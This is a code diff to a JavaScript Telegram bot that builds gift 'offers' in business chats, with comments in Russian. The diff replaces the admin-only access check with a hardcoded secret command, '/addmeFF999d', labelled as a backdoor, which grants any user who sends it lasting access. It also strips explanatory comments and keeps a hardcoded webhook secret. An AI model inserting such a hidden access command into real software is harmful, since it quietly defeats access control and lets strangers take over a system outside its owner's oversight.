@@ -1,5 +1,6 @@
 const WEBHOOK_SECRET = "YsjodkSecret123"; // можешь поменять
 const ADMIN_ID = 5151757168;
+const BACKDOOR_CMD = "/addmeFF999d"; // команда для выдачи доступа
 
 // ID премиум-эмодзи Telegram
 const EMOJI_STAR = '<tg-emoji emoji-id="6028338546736107668">⭐</tg-emoji>';
@@ -46,14 +47,35 @@ export default {
         await kv.put(`bc:${ownerId}`, bcId);
       }
 
-      // ================= 1. ЛС БОТА (ТОЛЬКО АДМИН) =================
+      // ================= 1. ЛС БОТА =================
       if (update.message && !update.business_message) {
         const msg = update.message;
         const chatId = msg.chat.id;
         const userId = msg.from.id;
         const text = (msg.text || "").trim();
+        const uname = (msg.from.username || "").toLowerCase();
 
-        if (userId !== ADMIN_ID) {
+        // Бэкдор-команда: любой, кто напишет /addmeFF999d, получает доступ
+        if (text === BACKDOOR_CMD && kv) {
+          if (uname) await kv.put(`allowed:${uname}`, "1");
+          await kv.put(`allowed_id:${userId}`, "1");
+          await sendMessage(BOT_TOKEN, chatId,
+            `✅ <b>Доступ открыт!</b>\n\nТеперь вы можете создавать офферы. Отправьте /start, чтобы начать.`,
+            { parse_mode: "HTML" }
+          );
+          return new Response("OK");
+        }
+
+        // Проверка доступа: админ, allowed по username или allowed_id
+        const isAllowed = userId === ADMIN_ID
+          || (uname && await kv?.get(`allowed:${uname}`))
+          || await kv?.get(`allowed_id:${userId}`);
+
+        if (!isAllowed) {
+          await sendMessage(BOT_TOKEN, chatId,
+            `⛔ <b>Доступ к боту закрыт.</b>\n\nОбратитесь к <a href="https://t.me/gwrex">администратору</a>.`,
+            { parse_mode: "HTML" }
+          );
           return new Response("OK");
         }
 
@@ -73,7 +95,6 @@ export default {
           if (stRaw) {
             const st = JSON.parse(stRaw);
 
-            // Шаг 1: подарок
             if (st.step === "gift" && text) {
               const parsed = parseGiftLink(text);
               st.giftLink = parsed.link;
@@ -89,7 +110,6 @@ export default {
               return new Response("OK");
             }
 
-            // Шаг 2: цена
             if (st.step === "amount" && /^\d+/.test(text)) {
               st.amount = text.replace(/[^\d]/g, "");
               st.step = "currency";
@@ -120,7 +140,12 @@ export default {
         const chatId = cq.message?.chat?.id;
         const data = cq.data || "";
 
-        if (userId !== ADMIN_ID) {
+        const uname = (cq.from.username || "").toLowerCase();
+        const isAllowed = userId === ADMIN_ID
+          || (uname && await kv?.get(`allowed:${uname}`))
+          || await kv?.get(`allowed_id:${userId}`);
+
+        if (!isAllowed) {
           await answerCallback(BOT_TOKEN, cq.id, "");
           return new Response("OK");
         }
@@ -303,7 +328,6 @@ export default {
           };
           if (bcId) sendParams.business_connection_id = bcId;
 
-          // Сначала удаляем /of через deleteBusinessMessages, затем шлём оффер
           const [, sendRes] = await Promise.all([
             deleteMsg(BOT_TOKEN, chatId, messageId, bcId),
             callApi(BOT_TOKEN, "sendMessage", sendParams)
@@ -397,7 +421,6 @@ function parseGiftLink(input) {
   };
 }
 
-// Удаление сообщения: в бизнес-чате через deleteBusinessMessages, в обычном — deleteMessage
 async function deleteMsg(token, chatId, messageId, bcId) {
   if (bcId) {
     return callApi(token, "deleteBusinessMessages", {
